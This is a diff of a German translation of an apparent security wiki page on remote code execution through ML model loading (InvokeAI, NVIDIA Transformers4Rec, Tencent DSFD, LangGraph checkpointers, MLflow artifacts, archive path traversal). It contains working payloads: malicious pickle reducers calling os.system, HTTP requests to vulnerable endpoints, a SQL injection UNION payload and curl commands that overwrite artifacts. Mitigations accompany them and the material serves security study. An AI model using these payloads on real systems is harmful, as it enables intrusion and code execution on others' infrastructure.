+3. Lösen Sie den anfälligen Endpunkt aus (keine Authentifizierung erforderlich):
 
 ```python
 import requests
@@ -147,25 +147,25 @@ requests.post(
 
 4. Wenn InvokeAI die Datei herunterlädt, ruft es `torch.load()` auf → das `os.system`-Gadget wird ausgeführt und der Angreifer erhält Codeausführung im Kontext des InvokeAI-Prozesses.
 
-Fertiger Exploit: Das **Metasploit**-Modul `exploit/linux/http/invokeai_rce_cve_2024_12029` automatisiert den gesamten Ablauf.<sup>[[3]](#references)</sup>
+Fertiger Exploit: Das **Metasploit** -Modul `exploit/linux/http/invokeai_rce_cve_2024_12029` automatisiert den gesamten Ablauf.<sup>[[3]](#references)</sup>
 
-#### Bedingungen
+#### <span class="translation-source-anchor" id="conditions"></span>Bedingungen
 
-•  InvokeAI 5.3.1-5.4.2 (Scan-Flag standardmäßig **false**)
-•  `/api/v2/models/install` ist für den Angreifer erreichbar
+•  InvokeAI 5.3.1–5.4.2 (Scan-Flag standardmäßig **false**)
+•  `/api/v2/models/install` für den Angreifer erreichbar
 •  Der Prozess verfügt über Berechtigungen zum Ausführen von Shell-Befehlen
 
-#### Gegenmaßnahmen
+#### <span class="translation-source-anchor" id="mitigations"></span>Schutzmaßnahmen
 
-* Upgrade auf **InvokeAI ≥ 5.4.3** – der Patch setzt standardmäßig `scan=True` und führt vor der Deserialisierung einen Malware-Scan durch.<sup>[[2]](#references)</sup>
-* Verwende beim programmgesteuerten Laden von Checkpoints `torch.load(file, weights_only=True)` oder den neuen [`torch.load_safe`](https://pytorch.org/docs/stable/serialization.html#security)-Helper.
-* Erzwinge Allow-Lists / Signaturen für Modellquellen und führe den Dienst mit den geringstmöglichen Berechtigungen aus.
+* Aktualisieren Sie auf **InvokeAI ≥ 5.4.3** – der Patch setzt standardmäßig `scan=True` und führt vor der Deserialisierung einen Malware-Scan durch.<sup>[[2]](#references)</sup>
+* Verwenden Sie beim programmgesteuerten Laden von Checkpoints `torch.load(file, weights_only=True)` oder den neuen Hilfsaufruf [`torch.load_safe`](https://pytorch.org/docs/stable/serialization.html#security).
+* Setzen Sie Zulassungslisten und Signaturen für Modellquellen durch und betreiben Sie den Dienst nach dem Prinzip der geringsten Berechtigungen.
 
-> ⚠️ Beachte, dass **jedes** Python-Pickle-basierte Format (einschließlich vieler `.pt`-, `.pkl`-, `.ckpt`- und `.pth`-Dateien) grundsätzlich unsicher ist, wenn es aus nicht vertrauenswürdigen Quellen deserialisiert wird.
+> ⚠️ Denken Sie daran, dass **jedes** Python-Pickle-basierte Format (einschließlich vieler `.pt`-, `.pkl`-, `.ckpt`- und `.pth`-Dateien) grundsätzlich unsicher ist, wenn es aus nicht vertrauenswürdigen Quellen deserialisiert wird.
 
 ---
 
-Beispiel für eine Ad-hoc-Gegenmaßnahme, falls du ältere InvokeAI-Versionen hinter einem Reverse Proxy weiter betreiben musst:
+Beispiel für eine Ad-hoc-Abwehrmaßnahme, falls Sie ältere InvokeAI-Versionen hinter einem Reverse-Proxy weiter betreiben müssen:
 
 ```nginx
 location /api/v2/models/install {
@@ -174,15 +174,15 @@ location /api/v2/models/install {
 }
 ```
 
-### 🆕 NVIDIA Merlin Transformers4Rec RCE via unsicheres `torch.load` (CVE-2025-23298)
+### <span class="translation-source-anchor" id="-nvidia-merlin-transformers4rec-rce-via-unsafe-torchload-cve-2025-23298"></span>🆕 RCE in NVIDIA Merlin Transformers4Rec durch unsicheres `torch.load` (CVE-2025-23298)
 
-NVIDIA’s Transformers4Rec (Teil von Merlin) stellte einen unsicheren Checkpoint-Loader bereit, der `torch.load()` direkt mit benutzerdefinierten Pfaden aufrief. Da `torch.load` auf Python `pickle` basiert, kann ein vom Angreifer kontrollierter Checkpoint während der Deserialisierung über einen reducer beliebigen Code ausführen.<sup>[[5]](#references)</sup>
+NVIDIA Transformers4Rec (Teil von Merlin) verfügte über einen unsicheren Checkpoint-Lader, der `torch.load()` direkt auf vom Benutzer bereitgestellten Pfaden aufrief. Da `torch.load` auf Python-`pickle` basiert, kann ein von einem Angreifer kontrollierter Checkpoint während der Deserialisierung über einen Reducer beliebigen Code ausführen.<sup>[[5]](#references)</sup>
 
 Verwundbarer Pfad (vor dem Fix): `transformers4rec/torch/trainer/trainer.py` → `load_model_trainer_states_from_checkpoint(...)` → `torch.load(...)`.
 
-Warum dies zu RCE führt: Ein Objekt kann in Python pickle einen reducer (`__reduce__`/`__setstate__`) definieren, der eine aufrufbare Funktion und Argumente zurückgibt. Die Funktion wird während des Unpickling ausgeführt. Ist ein solches Objekt in einem Checkpoint enthalten, wird es ausgeführt, bevor irgendwelche Gewichte verwendet werden.
+Warum dies zu RCE führt: In Python-Pickle kann ein Objekt einen Reducer (`__reduce__`/`__setstate__`) definieren, der eine aufrufbare Funktion und Argumente zurückgibt. Die Funktion wird während des Unpicklings ausgeführt. Ist ein solches Objekt in einem Checkpoint enthalten, wird es ausgeführt, bevor irgendwelche Gewichte verwendet werden.
 
-Minimales Beispiel für einen bösartigen Checkpoint:
+Minimales Beispiel für einen schädlichen Checkpoint:
 
 ```python
 import torch
@@ -201,25 +201,25 @@ ckpt = {
 torch.save(ckpt, "malicious.ckpt")
 ```
 
-Verbreitungswege und Schadensradius:
-- Trojanisierte Checkpoints/Modelle, die über Repos, Buckets oder Artifact Registries geteilt werden
-- Automatisierte Resume-/Deploy-Pipelines, die Checkpoints automatisch laden
-- Die Ausführung erfolgt innerhalb von Trainings-/Inferenz-Workern, oft mit erhöhten Berechtigungen (z. B. als root in Containern)
+Übertragungswege und potenzieller Schadensumfang:
+- Manipulierte Checkpoints/Modelle, die über Repositories, Buckets oder Artefakt-Registries geteilt werden
+- Automatisierte Resume-/Bereitstellungspipelines, die Checkpoints automatisch laden
+- Die Ausführung erfolgt innerhalb von Trainings-/Inferenz-Workern, häufig mit erhöhten Berechtigungen (z. B. als Root in Containern)
 
-Behebung: Commit [b7eaea5](https://github.com/NVIDIA-Merlin/Transformers4Rec/pull/802/commits/b7eaea527d6ef46024f0a5086bce4670cc140903) (PR #802) ersetzte den direkten Aufruf von `torch.load()` durch einen eingeschränkten Deserializer mit Allowlist, implementiert in `transformers4rec/utils/serialization.py`. Der neue Loader validiert Typen/Felder und verhindert, dass beim Laden beliebige Callables aufgerufen werden.<sup>[[7]](#references)</sup>
+Fix: Commit [b7eaea5](https://github.com/NVIDIA-Merlin/Transformers4Rec/pull/802/commits/b7eaea527d6ef46024f0a5086bce4670cc140903) (PR #802) ersetzte den direkten Aufruf von `torch.load()` durch einen eingeschränkten Deserialisierer mit Zulassungsliste, der in `transformers4rec/utils/serialization.py` implementiert ist. Der neue Lader überprüft Typen und Felder und verhindert, dass während des Ladens beliebige aufrufbare Funktionen ausgeführt werden.<sup>[[7]](#references)</sup>
 
-Spezielle Schutzmaßnahmen für PyTorch-Checkpoints:
-- Unpickle keine nicht vertrauenswürdigen Daten. Bevorzuge nach Möglichkeit nicht ausführbare Formate wie [Safetensors](https://huggingface.co/docs/safetensors/index) oder ONNX.
-- Wenn du PyTorch-Serialisierung verwenden musst, stelle sicher, dass `weights_only=True` gesetzt ist (wird von neueren PyTorch-Versionen unterstützt), oder verwende einen benutzerdefinierten Unpickler mit Allowlist, ähnlich wie im Transformers4Rec-Patch.<sup>[[4]](#references)</sup>
-- Erzwinge die Überprüfung der Modellherkunft/-signaturen und führe die Deserialisierung in einer Sandbox aus (seccomp/AppArmor; kein root-Benutzer; eingeschränktes Dateisystem und kein ausgehender Netzwerkverkehr).
-- Überwache ML-Services zum Zeitpunkt des Ladens von Checkpoints auf unerwartete Child-Prozesse; verfolge die Verwendung von `torch.load()`/`pickle`.
+Sicherheitshinweise speziell für PyTorch-Checkpoints:
+- Deserialisieren Sie keine nicht vertrauenswürdigen Daten mit Unpickling. Bevorzugen Sie nach Möglichkeit nicht ausführbare Formate wie [Safetensors](https://huggingface.co/docs/safetensors/index) oder ONNX.
+- Wenn Sie PyTorch-Serialisierung verwenden müssen, stellen Sie sicher, dass `weights_only=True` gesetzt ist (wird von neueren PyTorch-Versionen unterstützt), oder verwenden Sie einen benutzerdefinierten Unpickler mit Zulassungsliste, ähnlich dem Transformers4Rec-Patch.<sup>[[4]](#references)</sup>
+- Setzen Sie die Herkunft und Signaturen von Modellen durch und isolieren Sie die Deserialisierung in einer Sandbox (seccomp/AppArmor; Nicht-Root-Benutzer; eingeschränktes Dateisystem und kein ausgehender Netzwerkverkehr).
+- Überwachen Sie ML-Dienste beim Laden von Checkpoints auf unerwartete Kindprozesse; verfolgen Sie die Verwendung von `torch.load()`/`pickle`.
 
-POC- und Referenzen zu verwundbaren Versionen/Patches:<sup>[[8]](#references)</sup><sup>[[9]](#references)</sup><sup>[[10]](#references)</sup>
+POC- und Referenzen zu verwundbaren Versionen und Patches:<sup>[[8]](#references)</sup><sup>[[9]](#references)</sup><sup>[[10]](#references)</sup>
 - Verwundbarer Loader vor dem Patch: https://gist.github.com/zdi-team/56ad05e8a153c84eb3d742e74400fd10.js<sup>[[8]](#references)</sup>
-- POC für einen schädlichen Checkpoint: https://gist.github.com/zdi-team/fde7771bb93ffdab43f15b1ebb85e84f.js<sup>[[9]](#references)</sup>
+- Proof of Concept für einen bösartigen Checkpoint: https://gist.github.com/zdi-team/fde7771bb93ffdab43f15b1ebb85e84f.js<sup>[[9]](#references)</sup>
 - Loader nach dem Patch: https://gist.github.com/zdi-team/a0648812c52ab43a3ce1b3a090a0b091.js<sup>[[10]](#references)</sup>
 
-## Beispiel – Erstellen eines schädlichen PyTorch-Modells
+## <span class="translation-source-anchor" id="example--crafting-a-malicious-pytorch-model"></span>Beispiel – Erstellen eines bösartigen PyTorch-Modells
 
 - Modell erstellen:
 
@@ -240,7 +240,7 @@ malicious_state = {"fc.weight": MaliciousPayload()}
 torch.save(malicious_state, "malicious_state.pth")
 ```
 
-- Lade das Modell:
+- Modell laden:
 
 ```python
 # victim_load.py
@@ -260,11 +260,11 @@ model.load_state_dict(torch.load("malicious_state.pth", weights_only=False))
 # /tmp/pwned.txt is created even if you get an error
 ```
 
-### Deserialization Tencent FaceDetection-DSFD resnet (CVE-2025-13715 / ZDI-25-1183)
+### <span class="translation-source-anchor" id="deserialization-tencent-facedetection-dsfd-resnet-cve-2025-13715--zdi-25-1183"></span>Deserialisierung in Tencent FaceDetection-DSFD resnet (CVE-2025-13715 / ZDI-25-1183)
 
-Tencent FaceDetection-DSFD stellt einen `resnet`-Endpoint bereit, der benutzergesteuerte Daten deserialisiert. ZDI bestätigte, dass ein Remote-Angreifer ein Opfer dazu bringen kann, eine bösartige Seite/Datei zu laden, diese einen manipulierten serialisierten Blob an den Endpoint übermitteln und die Deserialisierung als `root` auslösen zu lassen, was zu einer vollständigen Kompromittierung führt.
+Tencent FaceDetection-DSFD stellt einen `resnet`-Endpunkt bereit, der benutzergesteuerte Daten deserialisiert. ZDI bestätigte, dass ein Angreifer aus der Ferne ein Opfer dazu bringen kann, eine schädliche Seite/Datei zu laden, diese einen präparierten serialisierten Datenblock an den Endpunkt senden zu lassen und so die Deserialisierung als `root` auszulösen, was zur vollständigen Kompromittierung führt.
 
-Der Exploit-Ablauf ähnelt dem typischen Pickle-Missbrauch:
+Der Exploit-Ablauf entspricht dem typischen Pickle-Missbrauch:
 
 ```python
 import pickle, os, requests
@@ -278,17 +278,17 @@ requests.post("https://target/api/resnet", data=blob,
               headers={"Content-Type": "application/octet-stream"})
 ```
 
-Jedes Gadget, das während der Deserialisierung erreichbar ist (Konstruktoren, `__setstate__`, Framework-Callbacks usw.), kann auf dieselbe Weise als Waffe eingesetzt werden, unabhängig davon, ob der Transport HTTP, WebSocket oder eine Datei war, die in ein überwachtes Verzeichnis gelegt wurde.
+Jedes Gadget, das während der Deserialisierung erreichbar ist (Konstruktoren, `__setstate__`, Framework-Callbacks usw.), lässt sich auf dieselbe Weise für Angriffe nutzen – unabhängig davon, ob die Übertragung über HTTP, WebSocket oder eine Datei erfolgte, die in einem überwachten Verzeichnis abgelegt wurde.
 
 
 
-### LangGraph checkpointer SQLi → MessagePack RCE
+### LangGraph-Checkpointer-SQLi → MessagePack-RCE
 
-Diese Angriffskette ist interessant, weil der Angreifer **keine bösartige Modelldatei hochladen muss**. Stattdessen stellt die Anwendung eine **Persistenz-API für AI-Agenten** (`get_state_history(..., filter=...)`) bereit, und Benutzereingaben gelangen bis zum Checkpointer-Query-Builder.
+Diese Angriffskette ist interessant, weil der Angreifer **keine bösartige Modelldatei hochladen muss**. Stattdessen stellt die Anwendung eine **API zur Persistenz von KI-Agenten** (`get_state_history(..., filter=...)`) bereit, und Benutzereingaben gelangen bis zum Abfrage-Generator des Checkpointers.
 
-#### 1. Strukturelle SQLi in Metadatenfiltern
+#### <span class="translation-source-anchor" id="1-structural-sqli-in-metadata-filters"></span>1. Strukturelle SQLi in Metadatenfiltern
 
-Ein anfälliges SQLite-Muster sah folgendermaßen aus:
+Ein anfälliges SQLite-Muster sah so aus:
 
 ```python
 for query_key, query_value in filter.items():
@@ -298,11 +298,11 @@ for query_key, query_value in filter.items():
     )
 ```
 
-Der Wert wird später gebunden, aber `query_key` wird an den **JSON-Pfad-String** angehängt. Daher führt ein `'` innerhalb des Dictionary-Schlüssels aus `'$.{query_key}'` heraus und schleust SQL ein. Dasselbe gilt für **JSON-Pfade, Bezeichner, Operatoren, `LIMIT` und TTL-Felder**: Platzhalter schützen nur Werte, nicht die strukturelle Abfragesyntax.
+Der Wert wird später gebunden, aber `query_key` wird an den **JSON-Pfadstring** angehängt. Ein `'` innerhalb des Wörterbuchschlüssels bricht daher aus `'$.{query_key}'` aus und schleust SQL ein. Dieselbe Lehre gilt für **JSON-Pfade, Bezeichner, Operatoren, `LIMIT` und TTL-Felder**: Platzhalter schützen nur Werte, nicht die strukturelle Abfragesyntax.
 
-#### 2. `UNION SELECT` kann auf nachgelagerte Sinks zielen, nicht nur auf Datendiebstahl
+#### <span class="translation-source-anchor" id="2-union-select-can-target-downstream-sinks-not-just-data-theft"></span>2. `UNION SELECT` kann nachgelagerte Senken angreifen, nicht nur Daten stehlen
 
-Die Abfrage gibt `type` und serialisierte `checkpoint`-Bytes zurück, die später wie folgt verarbeitet werden:
+Die Abfrage liefert `type` und serialisierte Bytes des `checkpoint`, die anschließend wie folgt verarbeitet werden:
 
 ```python
 self.serde.loads_typed((type, checkpoint))
@@ -314,33 +314,33 @@ Das bedeutet, dass eine SQLi in der `WHERE`-Klausel eine **gefälschte Ergebnisz
 UNION SELECT 'thread1', 'ns', 'checkpoint1', NULL, 'msgpack', X'<payload>', '{}'
 ```
 
-Wenn späterer Code eine ausgewählte Spalte parst, deserialisiert, schreibt oder ausführt, ordne diese Spalten ihren Sinks zu. In diesem Fall macht die gefälschte Zeile aus SQLi eine **vom Angreifer kontrollierte Deserialisierung**.
+Wenn nachgelagerter Code eine ausgewählte Spalte parst, deserialisiert, schreibt oder ausführt, ordne diese Spalten den jeweiligen Senken zu. In diesem Fall macht die gefälschte Zeile aus der SQLi eine **vom Angreifer kontrollierte Deserialisierung**.
 
-#### 3. Unsichere MessagePack-Extension-Hooks sind gleichbedeutend mit Code-Gadgets
+#### <span class="translation-source-anchor" id="3-unsafe-messagepack-extension-hooks-are-equivalent-to-code-gadgets"></span>3. Unsichere MessagePack-Erweiterungshooks entsprechen Code-Gadgets
 
-LangGraphs `msgpack`-Pfad verwendete einen benutzerdefinierten Extension-Hook, der ein verschachteltes Tupel entpackte und Folgendes ausführte:
+Der `msgpack`-Pfad von LangGraph verwendete einen benutzerdefinierten Erweiterungshook, der ein verschachteltes Tupel entpackte und Folgendes ausführte:
 
 ```python
 getattr(importlib.import_module(tup[0]), tup[1])(tup[2])
 ```
 
-Ein MessagePack-Erweiterungsobjekt, das etwas Äquivalentes zu `("os", "system", "id > /tmp/pwned")` kodiert, importiert `os`, löst `system` auf und führt den Befehl aus. Prüfen Sie bei der Analyse von AI-Frameworks **benutzerdefinierte MessagePack-/JSON-/pickle-Reviver** auf dynamische Imports, Reflection oder den Aufruf beliebiger Callables.
+Ein MessagePack-Erweiterungsobjekt, das etwas Äquivalentes zu `("os", "system", "id > /tmp/pwned")` kodiert, importiert also `os`, löst `system` auf und führt den Befehl aus. Bei der Prüfung von KI-Frameworks sollten **benutzerdefinierte MessagePack-/JSON-/Pickle-Reviver** auf dynamische Importe, Reflection oder den Aufruf beliebiger Callables untersucht werden.
 
-#### 4. Praktisches Audit-Muster für Agent-Frameworks
+#### <span class="translation-source-anchor" id="4-practical-audit-pattern-for-agent-frameworks"></span>4. Praktisches Prüfmuster für Agenten-Frameworks
 
-Prüfen Sie alle benutzergesteuerten Eingaben, die Folgendes erreichen:
-- APIs zum Auflisten von State-History, Memory, Replay oder Checkpoints
-- Strukturierte Filter-Builder, die SQL- oder Redis-Abfragefragmente erzeugen
-- Benutzerdefinierte Deserialisierer (`pickle`, `msgpack`, `json`-Object-Hooks, YAML-Konstruktoren)
-- Recovery-Pfade, die den von der Persistence-Schicht zurückgegebenen Zeilen vertrauen
+Überprüfen Sie alle benutzergesteuerten Eingaben, die an Folgendes gelangen:
+- APIs zum Auflisten des Statusverlaufs, des Speichers, der Wiedergabe oder von Checkpoints
+- Builder für strukturierte Filter, die SQL- oder Redis-Abfragefragmente erzeugen
+- benutzerdefinierte Deserialisierer (`pickle`, `msgpack`, `json`-Objekthooks, YAML-Konstruktoren)
+- Wiederherstellungspfade, die den von der Persistenzschicht zurückgegebenen Datensätzen vertrauen
 
-Diese spezifische Angriffskette betraf selbst gehostete LangGraph-Deployments mit **SQLite**- oder **Redis**-Checkpointern, wenn nicht vertrauenswürdige Benutzer `filter` kontrollieren konnten. Die in der Offenlegung genannten gepatchten Versionen waren `langgraph-checkpoint-sqlite 3.0.1+`, `langgraph 1.0.10+`, `langgraph-checkpoint-redis 1.0.2+` und `langgraph-checkpoint 4.0.1+`.<sup>[[15]](#references)</sup>
+Diese konkrete Angriffskette betraf selbst gehostete LangGraph-Bereitstellungen mit **SQLite** - oder **Redis** -Checkpointern, wenn nicht vertrauenswürdige Benutzer `filter` kontrollieren konnten. In der Offenlegung genannte gepatchte Versionen waren `langgraph-checkpoint-sqlite 3.0.1+`, `langgraph 1.0.10+`, `langgraph-checkpoint-redis 1.0.2+` und `langgraph-checkpoint 4.0.1+`.<sup>[[15]](#references)</sup>
 
-### MLflow-PyFunc-Artefaktüberschreibung zu Pickle-RCE
+### <span class="translation-source-anchor" id="mlflow-pyfunc-artifact-overwrite-to-pickle-rce"></span>Überschreiben von MLflow-PyFunc-Artefakten zur Ausführung von Code über Pickle
 
-Ein aus einem `PythonModel` erstelltes MLflow-PyFunc-Modell kann das serialisierte Objekt als `python_model.pkl` speichern. Die Modellmetadaten geben `mlflow.pyfunc.model` als Loader an, und MLflows Implementierung verwendet diesen Dateinamen für das gespeicherte Python-Modell. Folglich kann Schreibzugriff auf den Artefaktspeicher zur Codeausführung in einer anderen Anwendung führen, die das Modell später lädt.<sup>[[17]](#references)[[18]](#references)</sup>
+Ein MLflow-PyFunc-Modell, das aus einem `PythonModel` erstellt wurde, kann das serialisierte Objekt als `python_model.pkl` speichern. Die Modellmetadaten geben `mlflow.pyfunc.model` als Loader an, und die MLflow-Implementierung verwendet diesen Dateinamen für das gespeicherte Python-Modell. Daher kann Schreibzugriff auf den Artefaktspeicher zur Codeausführung in einer anderen Anwendung führen, die das Modell später lädt.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Die nützliche Angriffskette lautet **Schreibberechtigung für Artefakte → Pickle-Datei ersetzen → einen Inference-Consumer dazu bringen, sie erneut zu laden**. Listen Sie für ein Experiment mit einem proxied `mlflow-artifacts:/...`-Root das Experiment sowie den Artefaktpfad für Run und Modell auf. Der Tracking-Server stellt `GET` und `PUT` unter `/api/2.0/mlflow-artifacts/artifacts/<artifact-path>` bereit.<sup>[[19]](#references)[[20]](#references)</sup>
+Die entscheidende Angriffskette lautet **Schreibberechtigung für Artefakte → Pickle-Datei ersetzen → einen Inferenz-Consumer dazu bringen, sie erneut zu laden**. Bei einem Experiment, das ein als Proxy verwendetes Stammverzeichnis `mlflow-artifacts:/...` nutzt, listen Sie die Artefaktpfade des Experiments, des Runs und des Modells auf. Der Tracking-Server stellt `GET` und `PUT` für `/api/2.0/mlflow-artifacts/artifacts/<artifact-path>`.<sup>[[19]](#references)[[20]](#references)</sup> bereit.
 
 ```bash
 # Preserve a copy and confirm the exact object first
@@ -354,7 +354,7 @@ curl -u USER:PASS -X PUT \
   --data-binary @payload.pkl
 ```
 
-Ein minimaler Reducer kann einen Befehl ausführen, sobald der Verbraucher das Artefakt unpickelt. Wenn die Payload mit der in `MLmodel` angegebenen Python-Version generiert wird, lassen sich Kompatibilitätsprobleme vermeiden.<sup>[[17]](#references)[[20]](#references)</sup>
+Ein minimaler Reducer kann einen Befehl ausführen, sobald der Consumer das Artefakt deserialisiert. Wenn Sie die Payload mit der in `MLmodel` angegebenen Python-Version erzeugen, vermeiden Sie Kompatibilitätsprobleme.<sup>[[17]](#references)[[20]](#references)</sup>
 
 ```python
 import os
@@ -368,17 +368,17 @@ with open("payload.pkl", "wb") as f:
     pickle.dump(Payload(), f)
 ```
 
-Löse den Vorgang aus, der **das vorhandene Modell lädt**, etwa eine Vorhersage, ein Scoring oder ein Deployment. Trainiere es nicht vorher erneut, da das Training das schädliche Artefakt durch ein neues Modell ersetzen könnte. Ein Anwendungsfehler widerlegt die Ausnutzung nicht: Der Reducer gibt den ganzzahligen Exit-Status des Befehls statt eines verwendbaren Modells zurück. Beginne mit einem beobachtbaren Nebeneffekt wie ICMP oder einem HTTP-Callback und ersetze ihn anschließend durch die endgültige Payload.<sup>[[20]](#references)</sup>
+Lösen Sie den Vorgang aus, der das **vorhandene Modell lädt**, etwa Vorhersage, Bewertung oder Bereitstellung. Trainieren Sie nicht zuerst erneut, da das Training das schädliche Artefakt durch ein neues Modell ersetzen kann. Ein Anwendungsfehler widerlegt eine Ausnutzung nicht: Der Reducer gibt den ganzzahligen Exit-Status des Befehls zurück, statt eines verwendbaren Modells. Beginnen Sie mit einem beobachtbaren Nebeneffekt, etwa einem ICMP- oder HTTP-Callback, und ersetzen Sie ihn anschließend durch die endgültige Payload.<sup>[[20]](#references)</sup>
 
-Unterscheide bei der Bewertung zwischen der Berechtigung, einen Run zu erstellen, und der Berechtigung, Artefakte eines anderen Runs zu überschreiben. Prüfe die Authentifizierung und die Update-Berechtigungen für einzelne Runs, untersuche unerwartete Änderungen an `python_model.pkl` und berücksichtige die Herkunft und Integrität des Modells als Teil der Ausführungsgrenze. Der aktuelle MLflow-Code unterstützt außerdem die Einstellung `MLFLOW_ALLOW_PICKLE_DESERIALIZATION=false` und empfiehlt models-from-code-Artefakte anstelle des Ladens von cloudpickle-Daten.<sup>[[18]](#references)[[19]](#references)[[20]](#references)</sup>
+Unterscheiden Sie bei der Sicherheitsüberprüfung zwischen der Berechtigung, einen Run zu erstellen, und der Berechtigung, Artefakte eines anderen Runs zu überschreiben. Überprüfen Sie die Authentifizierung und die Update-Berechtigungen pro Run, untersuchen Sie unerwartete Änderungen an `python_model.pkl` und behandeln Sie die Herkunft und Integrität des Modells als Teil der Ausführungsgrenze. Der aktuelle MLflow-Code unterstützt außerdem die Einstellung `MLFLOW_ALLOW_PICKLE_DESERIALIZATION=false` und empfiehlt Artefakte mit Modellen aus Code anstelle des Ladens von cloudpickle-Daten.<sup>[[18]](#references)[[19]](#references)[[20]](#references)</sup>
 
-### Offen zugängliche Model-Server und ML-Infrastruktur
+### <span class="translation-source-anchor" id="exposed-model-servers-and-ml-infrastructure"></span>Offen zugängliche Modellserver und ML-Infrastruktur
 
-Das Laden eines schädlichen Modells ist nicht die einzige Möglichkeit, Code auf ML-Infrastruktur auszuführen. APIs zur Job-Übermittlung, Endpunkte zur Code-Validierung und das Abrufen von Model-Registry-Modellen durch selbst gehostete AI-Services können auch ohne Modelldatei zur Codeausführung führen. Siehe [Offen zugängliche selbst gehostete AI-Services](AI-Exposed-Self-Hosted-AI-Services.md).
+Das Laden eines schädlichen Modells ist nicht die einzige Möglichkeit, Code auf ML-Infrastruktur auszuführen. APIs zur Auftragsübermittlung, Endpunkte zur Codevalidierung und das Abrufen von Modellregistern durch selbst gehostete KI-Dienste können auch ohne Modelldatei zur Codeausführung führen. Siehe [Offen zugängliche, selbst gehostete KI-Dienste](AI-Exposed-Self-Hosted-AI-Services.md).
 
-## Modelle für Path Traversal
+## <span class="translation-source-anchor" id="models-to-path-traversal"></span>Modelle zu Path Traversal
 
-Wie in [**diesem Blogbeitrag**](https://blog.huntr.com/pivoting-archive-slip-bugs-into-high-value-ai/ml-bounties) erläutert, basieren die meisten von verschiedenen AI-Frameworks verwendeten Modellformate auf Archiven, meist `.zip`. Daher ist es möglicherweise möglich, diese Formate für Path-Traversal-Angriffe auszunutzen und beliebige Dateien auf dem System zu lesen, auf dem das Modell geladen wird.<sup>[[16]](#references)</sup>
+Wie in [**diesem Blogbeitrag**](https://blog.huntr.com/pivoting-archive-slip-bugs-into-high-value-ai/ml-bounties) kommentiert, basieren die meisten von verschiedenen KI-Frameworks verwendeten Modellformate auf Archiven, üblicherweise `.zip`. Daher ist es möglicherweise möglich, diese Formate für Path-Traversal-Angriffe auszunutzen und so beliebige Dateien auf dem System zu lesen, auf dem das Modell geladen wird.<sup>[[16]](#references)</sup>
 
 Mit dem folgenden Code lässt sich beispielsweise ein Modell erstellen, das beim Laden eine Datei im Verzeichnis `/tmp` erstellt:
 
@@ -393,7 +393,7 @@ with tarfile.open("traversal_demo.model", "w:gz") as tf:
     tf.add("harmless.txt", filter=escape)
 ```
 
-Oder mit dem folgenden Code können Sie ein Modell erstellen, das beim Laden einen Symlink auf das Verzeichnis `/tmp` erstellt:
+Oder mit dem folgenden Code lässt sich ein Modell erstellen, das beim Laden einen symbolischen Link zum Verzeichnis `/tmp` erstellt:
 
 ```python
 import tarfile, pathlib
@@ -410,9 +410,9 @@ with tarfile.open("symlink_demo.model", "w:gz") as tf:
     tf.add(PAYLOAD)                      # rides the symlink
 ```
 
-### Tiefgehender Einblick: Keras-.keras-Deserialisierung und Gadget-Suche
+### <span class="translation-source-anchor" id="deep-dive-keras-keras-deserialization-and-gadget-hunting"></span>Tiefergehender Einblick: Deserialisierung von Keras-.keras-Dateien und Suche nach Gadgets
 
-Eine ausführliche Anleitung zu den Interna von .keras, RCE über Lambda-Layer, dem Problem beliebiger Imports in Versionen ≤ 3.8 und der Suche nach Gadgets innerhalb der Allowlist findest du hier:
+Einen gezielten Leitfaden zu den Interna von .keras, RCE über Lambda-Layer, dem Problem beliebiger Importe in Versionen ≤ 3.8 und der Suche nach Gadgets in der Allowlist nach dem Fix finden Sie hier:
 
 
 {{#ref}}
@@ -421,28 +421,28 @@ keras-model-deserialization-rce-and-gadget-hunting.md
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [OffSec-Blog – „CVE-2024-12029 – Deserialisierung nicht vertrauenswürdiger Daten in InvokeAI“](https://www.offsec.com/blog/cve-2024-12029/)
+- [1] [OffSec-Blog – „CVE-2024-12029 – InvokeAI: Deserialisierung nicht vertrauenswürdiger Daten“](https://www.offsec.com/blog/cve-2024-12029/)
 - [2] [InvokeAI-Patch-Commit 756008d](https://github.com/invoke-ai/invokeai/commit/756008dc5899081c5aa51e5bd8f24c1b3975a59e)
-- [3] [Dokumentation des Rapid7-Metasploit-Moduls](https://www.rapid7.com/db/modules/exploit/linux/http/invokeai_rce_cve_2024_12029/)
-- [4] [PyTorch – Sicherheitsüberlegungen zu torch.load](https://pytorch.org/docs/stable/notes/serialization.html#security)
-- [5] [ZDI-Blog – CVE-2025-23298: Erzielung von Remote Code Execution in NVIDIA Merlin](https://www.thezdi.com/blog/2025/9/23/cve-2025-23298-getting-remote-code-execution-in-nvidia-merlin)
+- [3] [Dokumentation zum Metasploit-Modul von Rapid7](https://www.rapid7.com/db/modules/exploit/linux/http/invokeai_rce_cve_2024_12029/)
+- [4] [PyTorch – Sicherheitshinweise zu torch.load](https://pytorch.org/docs/stable/notes/serialization.html#security)
+- [5] [ZDI-Blog – CVE-2025-23298: Remote-Code-Ausführung in NVIDIA Merlin](https://www.thezdi.com/blog/2025/9/23/cve-2025-23298-getting-remote-code-execution-in-nvidia-merlin)
 - [6] [ZDI-Sicherheitshinweis: ZDI-25-833](https://www.zerodayinitiative.com/advisories/ZDI-25-833/)
 - [7] [Transformers4Rec-Patch-Commit b7eaea5 (PR #802)](https://github.com/NVIDIA-Merlin/Transformers4Rec/pull/802/commits/b7eaea527d6ef46024f0a5086bce4670cc140903)
 - [8] [Verwundbarer Loader vor dem Patch (gist)](https://gist.github.com/zdi-team/56ad05e8a153c84eb3d742e74400fd10.js)
-- [9] [PoC für einen schädlichen Checkpoint (gist)](https://gist.github.com/zdi-team/fde7771bb93ffdab43f15b1ebb85e84f.js)
+- [9] [Proof of Concept für einen manipulierten Checkpoint (gist)](https://gist.github.com/zdi-team/fde7771bb93ffdab43f15b1ebb85e84f.js)
 - [10] [Loader nach dem Patch (gist)](https://gist.github.com/zdi-team/a0648812c52ab43a3ce1b3a090a0b091.js)
-- [11] [Hugging Face Transformers](https://github.com/huggingface/transformers)
-- [12] [Unit 42 – Remote Code Execution mit modernen AI/ML-Formaten und Bibliotheken](https://unit42.paloaltonetworks.com/rce-vulnerabilities-in-ai-python-libraries/)
+- [11] [Transformer von Hugging Face](https://github.com/huggingface/transformers)
+- [12] [Unit 42 – Remote-Code-Ausführung mit modernen KI-/ML-Formaten und -Bibliotheken](https://unit42.paloaltonetworks.com/rce-vulnerabilities-in-ai-python-libraries/)
 - [13] [Hydra-Dokumentation zu instantiate](https://hydra.cc/docs/advanced/instantiate_objects/overview/)
